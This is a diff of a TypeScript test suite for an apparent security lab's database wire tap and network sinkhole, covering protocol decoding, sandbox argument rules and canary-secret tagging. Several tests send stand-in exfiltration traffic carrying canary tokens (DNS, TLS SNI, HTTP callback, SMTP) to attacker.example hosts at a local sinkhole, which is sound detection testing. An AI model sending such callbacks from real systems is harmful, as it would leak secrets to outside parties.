@@ -5,25 +5,34 @@
  * attestation; every byte path below the engine boundary is real.
  */
 import assert from 'node:assert/strict'
-import { spawn } from 'node:child_process'
-import type { ChildProcess } from 'node:child_process'
 import { mkdtempSync, rmSync } from 'node:fs'
-import { connect, createServer } from 'node:net'
-import type { AddressInfo, Server, Socket } from 'node:net'
+import { connect } from 'node:net'
+import type { Socket } from 'node:net'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { after, describe, test } from 'node:test'
+import type { TestContext } from 'node:test'
 import { connect as tlsConnect } from 'node:tls'
 import { registerWatchedRunSecret } from '../src/server/boundary/transport/canary-broker-egress-capture.ts'
-import { LAB_DB_TAP_SCRIPT, planLabDbTap, startLabDbTap } from '../src/server/runtime/lab/lab-db-tap-sidecar.ts'
+import {
+  LAB_DB_TAP_SCRIPT,
+  planLabDbTap,
+  startLabDbTap,
+} from '../src/server/runtime/lab/lab-db-tap-sidecar.ts'
 import type { DbWireWitness } from '../src/server/runtime/lab/lab-db-tap-sidecar.ts'
 import { createDbWireDecoder } from '../src/server/runtime/lab/lab-db-wire-codecs.ts'
 import type { DbWireEvent } from '../src/server/runtime/lab/lab-db-wire-codecs.ts'
-import { labNetSinkholeIp, startLabNetSinkhole } from '../src/server/runtime/lab/lab-net-sinkhole-sidecar.ts'
+import {
+  labNetSinkholeIp,
+  startLabNetSinkhole,
+} from '../src/server/runtime/lab/lab-net-sinkhole-sidecar.ts'
 import type { NetSinkholeWitness } from '../src/server/runtime/lab/lab-net-sinkhole-sidecar.ts'
 import { buildLabContainerRunArgs } from '../src/server/runtime/lab/lab-proxy-container-args.ts'
 import type { LabContainerRunArgsInput } from '../src/server/runtime/lab/lab-proxy-container-args.ts'
 import type { DockerRunner } from '../src/server/runtime/lab/lab-proxy-spec.ts'
+import { listenDisposableStream } from '../src/server/runtime/disposable-handles.ts'
+import type { DisposableStreamListener } from '../src/server/runtime/disposable-handles.ts'
+import { fromTest, spawnDisposable } from './helpers/disposable.ts'
 import { LabRunWireSensors } from '../src/server/runtime/lab/lab-run-wire-sensors.ts'
 import { assertSandboxRuleArgv } from '../src/server/runtime/lab/sandbox-rule.ts'
 import { parseLabBridgeIpv4 } from '../src/server/runtime/lab/sandbox-rule-dns.ts'
@@ -116,29 +125,56 @@ describe('SANDBOX-RULE --dns admits only the lab-bridge sinkhole', () => {
     const argv = buildLabContainerRunArgs(
       runInput({ resolver: { kind: 'lab_sinkhole', ip: bridgeIp('10.220.4.14') } }),
     )
-    assert.deepEqual(argv.slice(argv.indexOf('--dns'), argv.indexOf('--dns') + 2), ['--dns', '10.220.4.14'])
+    assert.deepEqual(argv.slice(argv.indexOf('--dns'), argv.indexOf('--dns') + 2), [
+      '--dns',
+      '10.220.4.14',
+    ])
     assert.equal(assertSandboxRuleArgv(argv, 'lab'), 'run')
-    assert.equal(buildLabContainerRunArgs(runInput()).includes('--dns'), false, 'no sinkhole: no --dns')
+    assert.equal(
+      buildLabContainerRunArgs(runInput()).includes('--dns'),
+      false,
+      'no sinkhole: no --dns',
+    )
   })
 
   test('--ip pins only a lab-bridge pool address', () => {
     for (const value of ['8.8.8.8', '127.0.0.1', '169.254.169.254', '10.0.0.1', '10.220.64.0'])
-      assert.throws(() => assertSandboxRuleArgv(withFlags(['--ip', value]), 'lab'), /--ip only pins a lab-bridge/)
+      assert.throws(
+        () => assertSandboxRuleArgv(withFlags(['--ip', value]), 'lab'),
+        /--ip only pins a lab-bridge/,
+      )
     assert.equal(assertSandboxRuleArgv(withFlags(['--ip', '10.220.4.14']), 'lab'), 'run')
   })
 
   test('a DB behind a tap answers no network alias; its tap takes them over', () => {
     const tapped = buildLabContainerRunArgs(
-      runInput({ serviceName: 'db', networkAliases: ['postgres'], networkIdentity: { kind: 'behind_db_tap' } }),
+      runInput({
+        serviceName: 'db',
+        networkAliases: ['postgres'],
+        networkIdentity: { kind: 'behind_db_tap' },
+      }),
     )
     assert.equal(tapped.includes('--network-alias'), false)
-    assert.deepEqual(planLabDbTap({ kind: 'postgres', isPrimary: false }), { kind: 'tapped', protocol: 'postgres' })
-    assert.deepEqual(planLabDbTap({ kind: 'mariadb', isPrimary: false }), { kind: 'tapped', protocol: 'mysql' })
+    assert.deepEqual(planLabDbTap({ kind: 'postgres', isPrimary: false }), {
+      kind: 'tapped',
+      protocol: 'postgres',
+    })
+    assert.deepEqual(planLabDbTap({ kind: 'mariadb', isPrimary: false }), {
+      kind: 'tapped',
+      protocol: 'mysql',
+    })
     assert.equal(planLabDbTap({ kind: 'postgres', isPrimary: true }).kind, 'untapped')
     assert.equal(planLabDbTap({ kind: 'sqlite', isPrimary: false }).kind, 'untapped')
     assert.equal(planLabDbTap({ kind: null, isPrimary: false }).kind, 'untapped')
-    const unarmed = new LabRunWireSensors(async () => undefined).launchPlanFor('no-such-run', { kind: 'postgres', isPrimary: false })
-    assert.deepEqual(unarmed.networkIdentity, { kind: 'service_aliases' }, 'no armed run: the DB keeps its aliases')
+    const unarmed = new LabRunWireSensors(async () => undefined).launchPlanFor('no-such-run', {
+      kind: 'postgres',
+      isPrimary: false,
+    })
+    assert.deepEqual(
+      unarmed.networkIdentity,
+      { kind: 'service_aliases' },
+      'no armed run: the DB keeps its aliases',
+    )
     assert.equal(unarmed.tap.kind, 'untapped')
   })
 
@@ -154,7 +190,11 @@ describe('SANDBOX-RULE --dns admits only the lab-bridge sinkhole', () => {
 // ===========================================================================
 
 function pgStartup(params: Record<string, string>): Buffer {
-  const body = Buffer.from(Object.entries(params).map(([k, v]) => `${k}\0${v}\0`).join('') + '\0')
+  const body = Buffer.from(
+    Object.entries(params)
+      .map(([k, v]) => `${k}\0${v}\0`)
+      .join('') + '\0',
+  )
   const head = Buffer.alloc(8)
   head.writeInt32BE(8 + body.length)
   head.writeInt32BE(196_608, 4)
@@ -205,12 +245,22 @@ function mysqlHandshakeResponse(user: string, database: string): Buffer {
   const caps = Buffer.alloc(4)
   caps.writeUInt32LE(0x8 | 0x8000 | 0x200)
   const auth = Buffer.from('0123456789abcdef0123')
-  return Buffer.concat([caps, Buffer.alloc(4), Buffer.from([33]), Buffer.alloc(23), cstr(user), Buffer.from([auth.length]), auth, cstr(database)])
+  return Buffer.concat([
+    caps,
+    Buffer.alloc(4),
+    Buffer.from([33]),
+    Buffer.alloc(23),
+    cstr(user),
+    Buffer.from([auth.length]),
+    auth,
+    cstr(database),
+  ])
 }
 
 function bsonDoc(entries: ReadonlyArray<readonly [string, string | 'empty_doc']>): Buffer {
   const parts = entries.map(([key, value]) => {
-    if (value === 'empty_doc') return Buffer.concat([Buffer.from([0x03]), cstr(key), i32le(5), Buffer.from([0])])
+    if (value === 'empty_doc')
+      return Buffer.concat([Buffer.from([0x03]), cstr(key), i32le(5), Buffer.from([0])])
     const str = cstr(value)
     return Buffer.concat([Buffer.from([0x02]), cstr(key), i32le(str.length), str])
   })
@@ -244,7 +294,10 @@ function decodeAll(
   const out: DbWireEvent[] = []
   for (const [dir, bytes] of chunks) {
     const mid = Math.floor(bytes.length / 2)
-    out.push(...decoder.push(dir, bytes.subarray(0, mid)), ...decoder.push(dir, bytes.subarray(mid)))
+    out.push(
+      ...decoder.push(dir, bytes.subarray(0, mid)),
+      ...decoder.push(dir, bytes.subarray(mid)),
+    )
   }
   return [...out, ...decoder.end(true)]
 }
@@ -258,14 +311,26 @@ describe('db wire codecs decode from framing alone', () => {
       ['client', pgStartup({ user: 'app', database: 'appdb' })],
       ['server', pgMessage('R', i32(0))],
       ['client', pgMessage('Q', cstr("SELECT * FROM notes WHERE id = 'n-1'"))],
-      ['client', pgMessage('P', Buffer.concat([cstr('s1'), cstr('SELECT $1, $2'), i16(2), i32(25), i32(17)]))],
+      [
+        'client',
+        pgMessage(
+          'P',
+          Buffer.concat([cstr('s1'), cstr('SELECT $1, $2'), i16(2), i32(25), i32(17)]),
+        ),
+      ],
       ['client', pgBind()],
       ['client', pgMessage('X', Buffer.alloc(0))],
     ])
     assert.deepEqual(events, [
       { protocol: 'postgres', message: 'startup', user: 'app', database: 'appdb' },
       { protocol: 'postgres', message: 'query', sql: "SELECT * FROM notes WHERE id = 'n-1'" },
-      { protocol: 'postgres', message: 'parse', statement: 's1', sql: 'SELECT $1, $2', paramTypeOids: [25, 17] },
+      {
+        protocol: 'postgres',
+        message: 'parse',
+        statement: 's1',
+        sql: 'SELECT $1, $2',
+        paramTypeOids: [25, 17],
+      },
       {
         protocol: 'postgres',
         message: 'bind',
@@ -293,8 +358,17 @@ describe('db wire codecs decode from framing alone', () => {
       ['server', mysqlPacket(0, Buffer.from([10, ...Buffer.from('8.0.0\0')]))],
       ['client', mysqlPacket(1, mysqlHandshakeResponse('app', 'appdb'))],
       ['server', mysqlPacket(2, Buffer.from([0, 0, 0, 2, 0, 0, 0]))],
-      ['client', mysqlPacket(0, Buffer.concat([Buffer.from([0x03]), Buffer.from('SELECT 1 FROM t WHERE o = 7')]))],
-      ['client', mysqlPacket(0, Buffer.concat([Buffer.from([0x16]), Buffer.from('SELECT ? FROM t')]))],
+      [
+        'client',
+        mysqlPacket(
+          0,
+          Buffer.concat([Buffer.from([0x03]), Buffer.from('SELECT 1 FROM t WHERE o = 7')]),
+        ),
+      ],
+      [
+        'client',
+        mysqlPacket(0, Buffer.concat([Buffer.from([0x16]), Buffer.from('SELECT ? FROM t')])),
+      ],
       ['client', mysqlPacket(0, execute)],
       ['client', mysqlPacket(0, Buffer.concat([Buffer.from([0x02]), Buffer.from('other')]))],
     ])
@@ -313,7 +387,9 @@ describe('db wire codecs decode from framing alone', () => {
       ['server', mysqlPacket(2, Buffer.from([0xfe, ...Buffer.from('caching_sha2_password\0')]))],
       ['client', mysqlPacket(3, Buffer.concat([Buffer.from([0x03]), Buffer.from('auth-bytes')]))],
     ])
-    assert.deepEqual(events, [{ protocol: 'mysql', command: 'handshake', user: 'app', database: 'appdb' }])
+    assert.deepEqual(events, [
+      { protocol: 'mysql', command: 'handshake', user: 'app', database: 'appdb' },
+    ])
   })
 
   test('Mongo OP_MSG: command, $db, collection and document sequences', () => {
@@ -323,7 +399,9 @@ describe('db wire codecs decode from framing alone', () => {
       ['$db', 'app'],
     ])
     const doc = bsonDoc([['owner', 'u-1']])
-    const events = decodeAll('mongo', [['client', mongoOpMsg(body, { id: 'documents', docs: [doc, doc] })]])
+    const events = decodeAll('mongo', [
+      ['client', mongoOpMsg(body, { id: 'documents', docs: [doc, doc] })],
+    ])
     assert.deepEqual(events, [
       {
         protocol: 'mongo',
@@ -361,7 +439,9 @@ describe('db wire codecs decode from framing alone', () => {
     decoder.push('client', pgStartup({ user: 'app' }))
     const half = pgMessage('Q', cstr('SELECT 1')).subarray(0, 7)
     assert.deepEqual(decoder.push('client', half), [])
-    assert.deepEqual(decoder.end(false), [{ protocol: 'postgres', kind: 'stream_truncated', bufferedBytes: 7 }])
+    assert.deepEqual(decoder.end(false), [
+      { protocol: 'postgres', kind: 'stream_truncated', bufferedBytes: 7 },
+    ])
   })
 })
 
@@ -372,17 +452,16 @@ describe('db wire codecs decode from framing alone', () => {
 interface FakeEngine {
   readonly docker: DockerRunner
   readonly runs: string[][]
-  readonly children: ChildProcess[]
 }
 
 /** `teeRoute`: where the local tee listens and which local upstream port stands in for the DB container. */
 function fakeEngine(input: {
+  readonly t: Pick<TestContext, 'after'>
   readonly peerLabels: Record<string, string>
   readonly sensorDir: string
   readonly teeRoute?: { readonly listenPort: number; readonly upstreamPort: number }
 }): FakeEngine {
   const runs: string[][] = []
-  const children: ChildProcess[] = []
   const docker: DockerRunner = async (args, _signal, role) => {
     assertSandboxRuleArgv(args, role ?? 'lab')
     if (args[0] === 'run') {
@@ -391,10 +470,12 @@ function fakeEngine(input: {
       if (script >= 0 && input.teeRoute) {
         const sock = (args[script + 4] ?? '').replace('/kovo-proxy', input.sensorDir)
         const { listenPort, upstreamPort } = input.teeRoute
-        const child = spawn(process.execPath, ['-e', LAB_DB_TAP_SCRIPT, String(listenPort), '127.0.0.1', String(upstreamPort), sock], {
-          stdio: ['ignore', 'ignore', 'inherit'],
-        })
-        children.push(child)
+        spawnDisposable(
+          input.t,
+          process.execPath,
+          ['-e', LAB_DB_TAP_SCRIPT, String(listenPort), '127.0.0.1', String(upstreamPort), sock],
+          { stdio: ['ignore', 'ignore', 'inherit'] },
+        )
         await waitForPort(listenPort)
       }
       return ''
@@ -405,7 +486,7 @@ function fakeEngine(input: {
     if (args[0] === 'inspect') return JSON.stringify(input.peerLabels)
     return ''
   }
-  return { docker, runs, children }
+  return { docker, runs }
 }
 
 async function waitForPort(port: number): Promise<void> {
@@ -422,12 +503,10 @@ async function waitForPort(port: number): Promise<void> {
   }
 }
 
-async function freePort(): Promise<number> {
-  const server = createServer()
-  await new Promise<void>(r => server.listen(0, '127.0.0.1', r))
-  const { port } = server.address() as AddressInfo
-  await new Promise(r => server.close(r))
-  return port
+async function freePort(t: Pick<TestContext, 'after'>): Promise<number> {
+  const probe = await listenDisposableStream(fromTest(t), socket => socket.destroy(), { port: 0 })
+  await probe.close()
+  return probe.kind === 'tcp' ? probe.port : assert.fail('expected a TCP listener')
 }
 
 async function until<T>(read: () => T[], predicate: (items: T[]) => boolean): Promise<T[]> {
@@ -441,27 +520,31 @@ async function until<T>(read: () => T[], predicate: (items: T[]) => boolean): Pr
 const RUN_LABELS = { 'dev.kovo.lab': '1', 'dev.kovo.run': RUN_ID }
 
 /** A stand-in DB upstream: replies to each client chunk via `reply`. */
-async function fakeUpstream(reply: (chunk: Buffer, socket: Socket) => void, greet?: Buffer): Promise<Server> {
-  const server = createServer(socket => {
+function fakeUpstream(
+  t: Pick<TestContext, 'after'>,
+  reply: (chunk: Buffer, socket: Socket) => void,
+  greet?: Buffer,
+): Promise<DisposableStreamListener> {
+  const onConnection = (socket: Socket): void => {
     if (greet) socket.write(greet)
     socket.on('data', (chunk: Buffer) => reply(chunk, socket))
     socket.on('error', () => socket.destroy())
-  })
-  await new Promise<void>(r => server.listen(0, '127.0.0.1', r))
-  return server
+  }
+  return listenDisposableStream(fromTest(t), onConnection, { port: 0 })
 }
 
 async function withTap(
+  t: Pick<TestContext, 'after'>,
   protocol: 'postgres' | 'mysql' | 'redis',
-  upstream: Server,
+  upstream: DisposableStreamListener,
   peerLabels: Record<string, string>,
   client: (port: number) => Promise<void>,
   done: (witnesses: DbWireWitness[]) => boolean,
 ): Promise<{ witnesses: DbWireWitness[]; engine: FakeEngine }> {
   const sensorDir = mkdtempSync(join(scratch, 's-'))
-  const listenPort = await freePort()
-  const upstreamPort = (upstream.address() as AddressInfo).port
-  const engine = fakeEngine({ peerLabels, sensorDir, teeRoute: { listenPort, upstreamPort } })
+  const listenPort = await freePort(t)
+  const upstreamPort = upstream.kind === 'tcp' ? upstream.port : assert.fail('expected a TCP upstream')
+  const engine = fakeEngine({ t, peerLabels, sensorDir, teeRoute: { listenPort, upstreamPort } })
   const witnesses: DbWireWitness[] = []
   const tap = await startLabDbTap(engine.docker, {
     runId: RUN_ID,
@@ -486,8 +569,7 @@ async function withTap(
     await until(() => witnesses, done)
   } finally {
     await tap.close()
-    for (const child of engine.children) child.kill()
-    await new Promise(r => upstream.close(r))
+    await upstream.close()
   }
   return { witnesses, engine }
 }
@@ -510,11 +592,17 @@ function talk(port: number, steps: ReadonlyArray<Buffer>, awaitReplies: boolean)
 }
 
 describe('kovo-db-tap: the real tee script over TCP loopback, host-decoded and sealed', () => {
-  test('Postgres Query + Parse witnesses are attested, host-ordered and tagged with watched canaries', async () => {
-    const dispose = registerWatchedRunSecret(RUN_ID, { secretKind: 'principal_b_canary', value: 'canary-p6bc-7f3a' })
+  test('Postgres Query + Parse witnesses are attested, host-ordered and tagged with watched canaries', async t => {
+    const dispose = registerWatchedRunSecret(RUN_ID, {
+      secretKind: 'principal_b_canary',
+      value: 'canary-p6bc-7f3a',
+    })
     try {
-      const upstream = await fakeUpstream((_chunk, socket) => void socket.write(pgMessage('Z', Buffer.from('I'))))
+      const upstream = await fakeUpstream(t, 
+        (_chunk, socket) => void socket.write(pgMessage('Z', Buffer.from('I'))),
+      )
       const { witnesses, engine } = await withTap(
+        t,
         'postgres',
         upstream,
         RUN_LABELS,
@@ -535,13 +623,30 @@ describe('kovo-db-tap: the real tee script over TCP loopback, host-decoded and s
         witnesses.map(w => w.event),
         [
           { protocol: 'postgres', message: 'startup', user: 'app', database: 'appdb' },
-          { protocol: 'postgres', message: 'query', sql: "SELECT body FROM notes WHERE owner = 'canary-p6bc-7f3a'" },
-          { protocol: 'postgres', message: 'parse', statement: '', sql: 'SELECT 1', paramTypeOids: [] },
+          {
+            protocol: 'postgres',
+            message: 'query',
+            sql: "SELECT body FROM notes WHERE owner = 'canary-p6bc-7f3a'",
+          },
+          {
+            protocol: 'postgres',
+            message: 'parse',
+            statement: '',
+            sql: 'SELECT 1',
+            paramTypeOids: [],
+          },
         ],
       )
-      assert.deepEqual(witnesses.map(w => w.hostSeq), [1, 2, 3])
+      assert.deepEqual(
+        witnesses.map(w => w.hostSeq),
+        [1, 2, 3],
+      )
       for (const w of witnesses) {
-        assert.deepEqual(w.peer, { kind: 'attested', containerId: 'cid1234', containerName: 'kovo-lab-app-1' })
+        assert.deepEqual(w.peer, {
+          kind: 'attested',
+          containerId: 'cid1234',
+          containerName: 'kovo-lab-app-1',
+        })
         assert.equal(w.peerIp, '127.0.0.1')
         assert.equal(w.runId, RUN_ID)
       }
@@ -550,18 +655,22 @@ describe('kovo-db-tap: the real tee script over TCP loopback, host-decoded and s
       assert.equal(witnesses[1]?.watchedSecrets[0]?.secretKind, 'principal_b_canary')
       const run = engine.runs[0] ?? []
       assert.equal(run.includes('--read-only') && run.includes('ALL') && run.includes('none'), true)
-      assert.deepEqual(run.filter((_, i) => run[i - 1] === '--network-alias'), ['db', 'postgres'])
+      assert.deepEqual(
+        run.filter((_, i) => run[i - 1] === '--network-alias'),
+        ['db', 'postgres'],
+      )
     } finally {
       dispose()
     }
   })
 
-  test('MySQL COM_QUERY through the tee', async () => {
+  test('MySQL COM_QUERY through the tee', async t => {
     const greeting = mysqlPacket(0, Buffer.from([10, ...Buffer.from('8.0.0\0')]))
-    const upstream = await fakeUpstream((chunk, socket) => {
+    const upstream = await fakeUpstream(t, (chunk, socket) => {
       socket.write(mysqlPacket(2, Buffer.from([0, 0, 0, 2, 0, 0, 0])))
     }, greeting)
     const { witnesses } = await withTap(
+      t,
       'mysql',
       upstream,
       RUN_LABELS,
@@ -570,7 +679,13 @@ describe('kovo-db-tap: the real tee script over TCP loopback, host-decoded and s
           port,
           [
             mysqlPacket(1, mysqlHandshakeResponse('app', 'appdb')),
-            mysqlPacket(0, Buffer.concat([Buffer.from([0x03]), Buffer.from('SELECT * FROM invoices WHERE id = 9')])),
+            mysqlPacket(
+              0,
+              Buffer.concat([
+                Buffer.from([0x03]),
+                Buffer.from('SELECT * FROM invoices WHERE id = 9'),
+              ]),
+            ),
             mysqlPacket(0, Buffer.from([0x01])),
           ],
           true,
@@ -586,9 +701,10 @@ describe('kovo-db-tap: the real tee script over TCP loopback, host-decoded and s
     )
   })
 
-  test('Redis RESP through the tee; a foreign-run peer is never attested (0% FP)', async () => {
-    const upstream = await fakeUpstream((_chunk, socket) => socket.write('+OK\r\n'))
+  test('Redis RESP through the tee; a foreign-run peer is never attested (0% FP)', async t => {
+    const upstream = await fakeUpstream(t, (_chunk, socket) => socket.write('+OK\r\n'))
     const { witnesses } = await withTap(
+      t,
       'redis',
       upstream,
       { 'dev.kovo.lab': '1', 'dev.kovo.run': 'some-other-run' },
@@ -597,7 +713,10 @@ describe('kovo-db-tap: the real tee script over TCP loopback, host-decoded and s
     )
     assert.deepEqual(witnesses[0]?.event, { protocol: 'redis', args: ['GET', 'sess:u1'] })
     assert.equal(witnesses[0]?.peer.kind, 'rejected')
-    assert.equal(witnesses[0]?.peer.kind === 'rejected' ? witnesses[0].peer.reason : null, 'peer_foreign_run')
+    assert.equal(
+      witnesses[0]?.peer.kind === 'rejected' ? witnesses[0].peer.reason : null,
+      'peer_foreign_run',
+    )
   })
 })
 
@@ -628,10 +747,11 @@ function framed(msg: Buffer): Buffer {
 }
 
 async function withSinkhole(
+  t: Pick<TestContext, 'after'>,
   body: (socketPath: string, witnesses: NetSinkholeWitness[]) => Promise<void>,
 ): Promise<{ witnesses: NetSinkholeWitness[]; engine: FakeEngine }> {
   const sensorDir = mkdtempSync(join(scratch, 'n-'))
-  const engine = fakeEngine({ peerLabels: RUN_LABELS, sensorDir })
+  const engine = fakeEngine({ t, peerLabels: RUN_LABELS, sensorDir })
   const witnesses: NetSinkholeWitness[] = []
   const sinkhole = await startLabNetSinkhole(engine.docker, {
     runId: RUN_ID,
@@ -644,7 +764,8 @@ async function withSinkhole(
     signal: undefined,
     onContainerNamed: () => undefined,
     emit: (kind, _message, detail) => {
-      if (kind === 'lab.net_sinkhole.witness') witnesses.push(detail as unknown as NetSinkholeWitness)
+      if (kind === 'lab.net_sinkhole.witness')
+        witnesses.push(detail as unknown as NetSinkholeWitness)
     },
   })
   try {
@@ -656,7 +777,12 @@ async function withSinkhole(
 }
 
 /** Open one sidecar stream: write the preamble + `payload`, collect every reply byte until the host closes. */
-function stream(socketPath: string, head: Buffer, payload: Buffer, untilBytes?: number): Promise<Buffer> {
+function stream(
+  socketPath: string,
+  head: Buffer,
+  payload: Buffer,
+  untilBytes?: number,
+): Promise<Buffer> {
   return new Promise((resolve, reject) => {
     const socket = connect(socketPath)
     const chunks: Buffer[] = []
@@ -672,24 +798,53 @@ function stream(socketPath: string, head: Buffer, payload: Buffer, untilBytes?: 
 }
 
 describe('kovo-net-sinkhole: host-decoded DNS / TLS SNI / HTTP / SMTP / raw TCP witnesses', () => {
-  test('RFC 1035: A answers the pinned sinkhole address, AAAA gets NODATA, a response-bit query is refused', async () => {
-    const { witnesses, engine } = await withSinkhole(async socketPath => {
-      const a = await stream(socketPath, preamble(1, 53), framed(dnsQuery('canary-x1.attacker.example', 1)), 2)
+  test('RFC 1035: A answers the pinned sinkhole address, AAAA gets NODATA, a response-bit query is refused', async t => {
+    const { witnesses, engine } = await withSinkhole(t, async socketPath => {
+      const a = await stream(
+        socketPath,
+        preamble(1, 53),
+        framed(dnsQuery('canary-x1.attacker.example', 1)),
+        2,
+      )
       const answer = a.subarray(2)
       assert.equal(answer.readUInt16BE(0), 0xbeef)
       assert.equal(answer.readUInt16BE(2) & 0x800f, 0x8000, 'QR set, NOERROR')
       assert.equal(answer.readUInt16BE(6), 1, 'one answer')
       assert.deepEqual([...answer.subarray(answer.length - 4)], [10, 220, 4, 14])
-      const aaaa = await stream(socketPath, preamble(1, 53), framed(dnsQuery('canary-x1.attacker.example', 28)), 2)
+      const aaaa = await stream(
+        socketPath,
+        preamble(1, 53),
+        framed(dnsQuery('canary-x1.attacker.example', 28)),
+        2,
+      )
       assert.equal(aaaa.subarray(2).readUInt16BE(6), 0, 'NODATA')
-      const bad = await stream(socketPath, preamble(1, 53), framed(dnsQuery('x.example', 1, 0x8000)), 2)
+      const bad = await stream(
+        socketPath,
+        preamble(1, 53),
+        framed(dnsQuery('x.example', 1, 0x8000)),
+        2,
+      )
       assert.equal(bad.subarray(2).readUInt16BE(2) & 0xf, 1, 'FORMERR')
     })
     assert.deepEqual(
       witnesses.map(w => w.event),
       [
-        { kind: 'dns_query', transport: 'udp', qname: 'canary-x1.attacker.example', qtype: 1, qclass: 1, answer: 'sinkhole_a' },
-        { kind: 'dns_query', transport: 'udp', qname: 'canary-x1.attacker.example', qtype: 28, qclass: 1, answer: 'nodata' },
+        {
+          kind: 'dns_query',
+          transport: 'udp',
+          qname: 'canary-x1.attacker.example',
+          qtype: 1,
+          qclass: 1,
+          answer: 'sinkhole_a',
+        },
+        {
+          kind: 'dns_query',
+          transport: 'udp',
+          qname: 'canary-x1.attacker.example',
+          qtype: 28,
+          qclass: 1,
+          answer: 'nodata',
+        },
         { kind: 'dns_refused', transport: 'udp', rcode: 1, detail: 'QR bit set on a query' },
       ],
     )
@@ -698,47 +853,85 @@ describe('kovo-net-sinkhole: host-decoded DNS / TLS SNI / HTTP / SMTP / raw TCP 
       assert.equal(w.sinkholeIp, '10.220.4.14')
     }
     const run = engine.runs[0] ?? []
-    assert.deepEqual(run.slice(run.indexOf('--ip'), run.indexOf('--ip') + 2), ['--ip', '10.220.4.14'])
+    assert.deepEqual(run.slice(run.indexOf('--ip'), run.indexOf('--ip') + 2), [
+      '--ip',
+      '10.220.4.14',
+    ])
   })
 
-  test('TLS ClientHello SNI, HTTP Host, SMTP envelope + body, raw TCP payload, bare connect', async () => {
-    const { witnesses } = await withSinkhole(async (socketPath, live) => {
+  test('TLS ClientHello SNI, HTTP Host, SMTP envelope + body, raw TCP payload, bare connect', async t => {
+    const { witnesses } = await withSinkhole(t, async (socketPath, live) => {
       await new Promise<void>((resolve, reject) => {
         const raw = connect(socketPath, () => {
           raw.write(preamble(2, 443))
-          const tls = tlsConnect({ socket: raw, servername: 'canary-sni.attacker.example', rejectUnauthorized: false })
+          const tls = tlsConnect({
+            socket: raw,
+            servername: 'canary-sni.attacker.example',
+            rejectUnauthorized: false,
+          })
           tls.on('error', () => resolve())
           tls.on('close', () => resolve())
         })
         raw.on('error', reject)
       })
-      const http = await stream(socketPath, preamble(2, 80), Buffer.from('GET /cb?t=canary-h HTTP/1.1\r\nHOST: canary-h.attacker.example\r\n\r\n'))
+      const http = await stream(
+        socketPath,
+        preamble(2, 80),
+        Buffer.from('GET /cb?t=canary-h HTTP/1.1\r\nHOST: canary-h.attacker.example\r\n\r\n'),
+      )
       assert.match(http.toString('latin1'), /^HTTP\/1\.1 204 No Content\r\n/)
       const smtp = await stream(
         socketPath,
         preamble(2, 25),
-        Buffer.from('EHLO app\r\nMAIL FROM:<a@app.test>\r\nRCPT TO:<canary-m@attacker.example>\r\nDATA\r\nSubject: hi\r\n\r\nbody\r\n.\r\nQUIT\r\n'),
+        Buffer.from(
+          'EHLO app\r\nMAIL FROM:<a@app.test>\r\nRCPT TO:<canary-m@attacker.example>\r\nDATA\r\nSubject: hi\r\n\r\nbody\r\n.\r\nQUIT\r\n',
+        ),
       )
-      assert.match(smtp.toString('latin1'), /^220 kovo-sinkhole ESMTP\r\n250 kovo-sinkhole\r\n250 OK\r\n250 OK\r\n354 [^\n]*\n250 OK\r\n221 Bye\r\n$/)
+      assert.match(
+        smtp.toString('latin1'),
+        /^220 kovo-sinkhole ESMTP\r\n250 kovo-sinkhole\r\n250 OK\r\n250 OK\r\n354 [^\n]*\n250 OK\r\n221 Bye\r\n$/,
+      )
       await stream(socketPath, preamble(2, 8080), Buffer.from('\x00\x01binary-handshake\r\n'))
       await new Promise<void>(resolve => {
         const s = connect(socketPath, () => s.end(preamble(2, 443)))
         s.on('close', () => resolve())
       })
-      await until(() => live, ws => ws.some(w => w.event.kind === 'tcp_connect_only'))
+      await until(
+        () => live,
+        ws => ws.some(w => w.event.kind === 'tcp_connect_only'),
+      )
     })
     const events = witnesses.map(w => w.event)
     assert.deepEqual(events[0], { kind: 'tls_client_hello', sni: 'canary-sni.attacker.example' })
-    assert.deepEqual(events[1], { kind: 'http_request', method: 'GET', target: '/cb?t=canary-h', host: 'canary-h.attacker.example' })
+    assert.deepEqual(events[1], {
+      kind: 'http_request',
+      method: 'GET',
+      target: '/cb?t=canary-h',
+      host: 'canary-h.attacker.example',
+    })
     assert.deepEqual(
-      events.filter(e => e.kind === 'smtp_command').map(e => (e.kind === 'smtp_command' ? `${e.verb} ${e.argument}` : '')),
-      ['EHLO app', 'MAIL FROM:<a@app.test>', 'RCPT TO:<canary-m@attacker.example>', 'DATA ', 'QUIT '],
+      events
+        .filter(e => e.kind === 'smtp_command')
+        .map(e => (e.kind === 'smtp_command' ? `${e.verb} ${e.argument}` : '')),
+      [
+        'EHLO app',
+        'MAIL FROM:<a@app.test>',
+        'RCPT TO:<canary-m@attacker.example>',
+        'DATA ',
+        'QUIT ',
+      ],
     )
     const data = events.find(e => e.kind === 'smtp_data')
     assert.equal(data?.kind === 'smtp_data' ? data.text : null, 'Subject: hi\r\n\r\nbody\r\n')
     const raw = events.find(e => e.kind === 'tcp_payload')
-    assert.equal(raw?.kind === 'tcp_payload' ? Buffer.from(raw.headBase64, 'base64').toString('latin1') : null, '\x00\x01binary-handshake\r\n')
+    assert.equal(
+      raw?.kind === 'tcp_payload' ? Buffer.from(raw.headBase64, 'base64').toString('latin1') : null,
+      '\x00\x01binary-handshake\r\n',
+    )
     assert.equal(events.at(-1)?.kind, 'tcp_connect_only')
-    assert.deepEqual(witnesses.map(w => w.hostSeq), witnesses.map((_, i) => i + 1))
+    assert.deepEqual(
+      witnesses.map(w => w.hostSeq),
+      witnesses.map((_, i) => i + 1),
+    )
   })
 })
